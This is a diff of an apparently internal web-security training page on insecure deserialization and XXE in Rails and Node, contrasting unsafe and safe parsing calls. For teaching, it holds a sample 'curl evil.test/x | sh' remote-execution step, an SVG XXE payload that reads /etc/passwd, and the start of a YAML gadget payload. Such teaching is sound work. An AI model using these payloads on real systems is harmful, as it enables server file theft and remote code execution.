@@ -36,7 +36,7 @@
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="manifest" href="site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="assets/site.css?v=9e0b4112e4">
+<link rel="stylesheet" href="assets/site.css?v=87ace4bf5b">
 <script src="assets/consent.js?v=037bb4728c"></script>
 </head>
 <body data-slug="14-deserialization-and-xxe">
@@ -81,18 +81,24 @@
 <a href="22-additional-resources.html" title="Additional Resources">22·resources</a>
 <span class="grp">| questionnaires:</span>
 <a href="q1-developer-survey.html" title="Developer Security Survey">Q1·developer</a>
-<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav></header>
+<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav>
+<div class="topnav"><a class="tn-prev" href="13-ssrf.html" title="13 Server-Side Request Forgery"><i>◀</i><span>13 Server-Side Request Forgery</span></a><a class="tn-next" href="15-environmental-security.html" title="15 Environmental Security"><span>15 Environmental Security</span><i>▶</i></a></div>
+
+</header>
   <main>
 <div class="col">
 <p class="prompt">guest@websec ~ % <b>man 14-deserialization-and-xxe</b></p>
 <h1>14 · Deserialization and XXE</h1>
-<p class="lede">Some data formats can rebuild any object, read files, or balloon to gigabytes. Parse them from strangers and the input decides what your server does.</p>
-<div class="tldr">Parse untrusted input as plain data only: use <code>JSON.parse</code> or <code>YAML.safe_load</code>, never <code>Marshal.load</code> or <code>YAML.unsafe_load</code>, and keep Nokogiri's safe defaults (never enable <code>noent</code> or <code>dtdload</code>).</div>
+<p class="lede">Unsafe parsers let untrusted input instantiate arbitrary objects, read server files, or blow up memory.</p>
+<div class="tldr">Parse untrusted input as plain data only (<code>JSON.parse</code>, <code>YAML.safe_load</code>), never <code>Marshal.load</code> or <code>YAML.unsafe_load</code>, and keep Nokogiri's safe defaults (no <code>noent</code> or <code>dtdload</code>).</div>
+
 <h2 class="h-danger">14.1 Insecure deserialization</h2>
-<p>JSON only rebuilds plain data. Ruby's <code>Marshal</code> and YAML with object tags can rebuild <i>any class</i>.</p>
-<p>So the attacker picks which objects get built. Chain a few ordinary classes together and you get code execution from one request.</p>
-<div class="warn">Rails got hit by this in 2013: one POST could take over any Rails app on the internet.</div>
-<div class="anim" data-actors="Attacker|Rails app|Ruby runtime" data-title="Deserialization to code execution"><script type="application/json">[{"f": 0, "t": 1, "l": "cookie / param / upload containing a Marshal or YAML payload", "k": "a", "c": "The attacker sends serialized data that describes objects, not just values."}, {"n": 1, "l": "Marshal.load(data) / YAML.unsafe_load(data)", "k": "a", "c": "Our code rebuilds whatever objects the bytes describe."}, {"f": 1, "t": 2, "l": "instantiate gadget classes from loaded gems", "k": "a", "c": "Ordinary classes are chained so that their initialization or cleanup code calls something dangerous."}, {"n": 2, "l": "system(\"curl evil.test/x | sh\")", "k": "a", "c": "<b>Remote code execution<\/b>, without any bug in our own logic."}, {"n": 1, "l": "JSON.parse / YAML.safe_load", "k": "k", "c": "Safe parsers only build plain data types and refuse object tags."}]</script></div>
+<p><code>Marshal</code> and unsafe YAML can rebuild <i>any loaded class</i>; chaining ordinary classes ("gadgets") turns one request into remote code execution.</p>
+<div class="ig ig-vs">
+<div class="bad"><b>✗ Don't (rebuilds objects)</b><ul><li><code>Marshal.load(untrusted)</code></li><li><code>YAML.unsafe_load(text)</code></li><li><code>cookies_serializer = :marshal</code></li><li><code>node-serialize.unserialize()</code></li></ul></div>
+<div class="ok"><b>✓ Do (plain data only)</b><ul><li><code>JSON.parse(body)</code></li><li><code>YAML.safe_load(text)</code></li><li><code>cookies_serializer = :json</code></li><li><code>js-yaml</code> 4.x <code>yaml.load()</code></li></ul></div>
+</div>
+<div class="anim" data-actors="Attacker|Rails app|Ruby runtime" data-title="Deserialization to code execution"><script type="application/json">[{"f": 0, "t": 1, "l": "cookie / param / upload containing a Marshal or YAML payload", "k": "a", "c": "Attacker sends serialized data describing objects, not plain values."}, {"n": 1, "l": "Marshal.load(data) / YAML.unsafe_load(data)", "k": "a", "c": "Server rebuilds whatever classes the bytes specify."}, {"f": 1, "t": 2, "l": "instantiate gadget classes from loaded gems", "k": "a", "c": "Chained classes trigger dangerous methods during init or cleanup."}, {"n": 2, "l": "system(\"curl evil.test/x | sh\")", "k": "a", "c": "<b>Remote code execution<\/b>, without any bug in our own logic."}, {"n": 1, "l": "JSON.parse / YAML.safe_load", "k": "k", "c": "Safe parsers only build plain data types and reject object tags."}]</script></div>
 <div class="demo"><header><b>sim: loading a YAML document</b><span>pattern-based simulation of Psych's behavior</span></header><div class="body">
 <label for="ym-in">YAML from the request</label>
 <textarea id="ym-in" rows="6">--- !ruby/object:Gem::Installer
@@ -115,44 +121,48 @@ i: x
 <div class="box"><p class="cap g">YAML.load (Psych 4+, Ruby 3.1+)</p><div class="out" id="ym-b"></div></div>
 <div class="box"><p class="cap g">JSON.parse</p><div class="out" id="ym-c"></div></div>
 </div></div></div>
-<p>Defenses:</p>
-<ul>
-<li>Use <b>JSON</b> for anything from outside.</li>
-<li>Need YAML from users? <code>YAML.safe_load</code>.</li>
-<li>Never <code>Marshal.load</code> untrusted bytes.</li>
-
-</ul>
-<div class="rp partial">Modern Rails is safe by default: JSON cookies, no XML params, safe YAML. <b>Check older apps</b> for a <code>:marshal</code> cookie serializer and any <code>Marshal.load</code>.</div><div class="code">
-<pre data-lang="rails"><span class="c"># safe by default on Ruby 3.1+ (Psych 4)</span>
+<div class="rp partial">Rails 8 is safe by default (JSON cookies, Psych 4). Audit older apps for <code>:marshal</code> cookies or <code>Marshal.load</code>.</div>
+<div class="code">
+<pre data-lang="rails"><span class="c"># safe by default on Ruby 3.1+ / Ruby 4 (Psych 4+)</span>
 YAML.load(user_yaml)                                        <span class="c"># plain types only</span>
 YAML.safe_load(user_yaml, permitted_classes: [Date, Symbol])
 JSON.parse(user_json)
 
-<span class="bad">YAML.unsafe_load(user_yaml)        # arbitrary objects</span>
+<span class="bad">YAML.unsafe_load(user_yaml)                     # arbitrary objects</span>
 <span class="bad">Marshal.load(Base64.decode64(params[:state]))   # RCE</span>
 
-<span class="c"># config/initializers/cookies_serializer.rb (older apps: check this!)</span>
+<span class="c"># config/initializers/cookies_serializer.rb</span>
 Rails.application.config.action_dispatch.cookies_serializer = :json</pre>
-<pre data-lang="node"><span class="c">// JS: JSON.parse is data-only. Danger comes from libraries that revive objects</span>
+<pre data-lang="node"><span class="c">// JS: JSON.parse is data-only. Danger comes from object-reviving libraries.</span>
 JSON.parse(body);                                   <span class="ok">// plain data</span>
-<span class="bad">require("node-serialize").unserialize(body);        // has executed functions (CVE-2017-5941)</span>
-<span class="bad">yaml.load(text)                                     // js-yaml 3.x: can build functions (4.x is safe)</span></pre>
+<span class="bad">require("node-serialize").unserialize(body);        // executes functions (CVE-2017-5941)</span>
+<span class="bad">yaml.load(text)                                     // js-yaml 3.x: unsafe (4.x is safe)</span></pre>
 </div>
+<div class="term" data-title="audit repo for unsafe deserializers" data-prompt="~ %"><script type="application/json">[{"c":"rg 'Marshal\\.load|YAML\\.unsafe_load|cookies_serializer.*marshal' app/ config/","o":"(no matches)","n":"Zero hits means no obvious Ruby RCE deserializers."},{"c":"bin/rails runner 'puts Rails.application.config.action_dispatch.cookies_serializer'","o":"json","n":"Confirm session cookies use :json, not :marshal or :hybrid."}]</script></div>
+
 <h2 class="h-danger">14.2 XML External Entities (XXE)</h2>
-<p>XML can point to external files. A careless parser will read <code>/etc/passwd</code> and hand it back, or expand a 1 KB file into gigabytes.</p>
-<p>XML hides in SAML, RSS, SVG and Office files.</p>
-<div class="anim" data-actors="Attacker|Rails app (XML import)|Server filesystem" data-title="XXE reading a server file"><script type="application/json">[{"f": 0, "t": 1, "l": "upload: <!ENTITY x SYSTEM \"file:///etc/passwd\"> … <name>&x;<\/name>", "k": "a", "c": "An XML upload declares an external entity and uses it in a field."}, {"n": 1, "l": "parser with NOENT / DTDLOAD enabled", "k": "a", "c": "Some parser options tell it to substitute external entities."}, {"f": 1, "t": 2, "l": "read /etc/passwd", "k": "a", "c": "The parser reads the file on the server."}, {"f": 1, "t": 0, "l": "\"Imported contact: root:x:0:0:…\"", "k": "a", "c": "The file's contents come back inside the imported data."}, {"n": 1, "l": "Nokogiri defaults: no entity substitution, no network", "k": "k", "c": "With Nokogiri's default options, the entity stays an unresolved reference."}]</script></div>
+<p>XML hides in SAML, RSS, SVG, and Office files; enabling external entities lets attackers read <code>/etc/passwd</code> or trigger Billion Laughs DoS.</p>
+<div class="anim" data-actors="Attacker|Rails app (XML import)|Server filesystem" data-title="XXE reading a server file"><script type="application/json">[{"f": 0, "t": 1, "l": "upload: <!ENTITY x SYSTEM \"file:///etc/passwd\"> … <name>&x;<\/name>", "k": "a", "c": "XML upload declares an external entity and references it in a field."}, {"n": 1, "l": "parser with NOENT / DTDLOAD enabled", "k": "a", "c": "Parser options tell it to substitute external entities."}, {"f": 1, "t": 2, "l": "read /etc/passwd", "k": "a", "c": "Parser reads the local file on the server."}, {"f": 1, "t": 0, "l": "\"Imported contact: root:x:0:0:…\"", "k": "a", "c": "File contents leak back inside the imported data."}, {"n": 1, "l": "Nokogiri defaults: no entity substitution, no network", "k": "k", "c": "With default options, the entity stays unresolved."}]</script></div>
 <div class="demo"><header><b>sim: billion laughs</b><span>how nested entities explode</span></header><div class="body">
 <div class="row"><label for="bl-lv">nesting levels</label><input id="bl-lv" max="10" min="1" style="flex:1;min-width:60px;accent-color:var(--fg)" type="range" value="9"/><span id="bl-lvv"></span></div>
 <pre class="plain" id="bl-doc" style="margin-top:8px;font-size:12px"></pre>
 <div class="out" id="bl-out" style="margin-top:8px"></div>
 </div></div>
-<div class="rp yes">Nokogiri is safe by default. Just never pass <code>noent</code> or <code>dtdload</code>.</div><div class="code">
+<div class="code" data-label="svg · hidden XXE payload"><pre>&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE svg [ &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt; ]&gt;
+&lt;svg xmlns="http://www.w3.org/2000/svg"&gt;&lt;text&gt;&amp;xxe;&lt;/text&gt;&lt;/svg&gt;</pre></div>
+<div class="rp yes">Nokogiri is safe by default. Never pass <code>noent</code> or <code>dtdload</code>.</div>
+<div class="code">
 <pre data-lang="rails">doc = Nokogiri::XML(upload.read)                 <span class="c"># safe defaults</span>
 doc = Nokogiri::XML(upload.read) { |c| c.strict.nonet }
 
 <span class="bad">Nokogiri::XML(xml) { |c| c.noent.dtdload }        # enables XXE</span>
 <span class="bad">Nokogiri::XML(xml, nil, nil, Nokogiri::XML::ParseOptions::NOENT)</span></pre>
+<pre data-lang="node"><span class="c">// Node: disable entity processing in fast-xml-parser</span>
+import { XMLParser } from "fast-xml-parser";
+const parser = new XMLParser({ processEntities: false });
+const doc = parser.parse(uploadXml);
+<span class="bad">libxmljs.parseXml(uploadXml, { noent: true });   // enables XXE</span></pre>
 </div>
 
 <h2 class="h-try" id="check">Check yourself</h2>
@@ -164,7 +174,7 @@ doc = Nokogiri::XML(upload.read) { |c| c.strict.nonet }
   </main>
   <footer class="site">Based on the <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), the <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, the <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> and <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla's Web Security Guidelines</a>. Written for our dev team; code samples are illustrative.</footer>
 </div>
-<script src="assets/site.js?v=3679aafbd8"></script>
+<script src="assets/site.js?v=c2576142b5"></script>
 <script src="assets/pages/14-deserialization-and-xxe.js?v=6106191d32"></script>
 </body>
 </html>
